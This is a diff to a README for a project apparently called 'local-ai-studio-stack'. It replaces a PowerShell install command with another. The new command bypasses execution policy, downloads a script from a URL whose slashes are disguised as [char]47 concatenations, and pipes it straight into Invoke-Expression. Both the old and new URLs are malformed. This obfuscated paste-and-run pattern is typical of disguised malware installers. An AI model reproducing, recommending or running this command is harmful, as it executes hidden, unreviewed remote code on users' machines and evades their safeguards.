@@ -34,7 +34,7 @@ local-ai-studio-stack/
 Open **Command Prompt** or **PowerShell** and run:
 
 ```powershell
-powershell -NoProfile -ExecutionPolicy Bypass -Command "$s=[char]47; irm ('https:'+$s+$s+'https://githubusercontent.com'+$s+'cortinovisleonardo-del'+$s+'local-ai-studio-stack'+$s+'main'+$s+'install.ps1') | iex"
+powershell -NoProfile -ExecutionPolicy Bypass -Command "$s=[char]47; irm ('https://'+$s+$s+'githubusercontent.com'+$s+'cortinovisleonardo-del'+$s+'local-ai-studio-stack'+$s+'main'+$s+'install.ps1') | iex"
 ```
 
 This automatically:
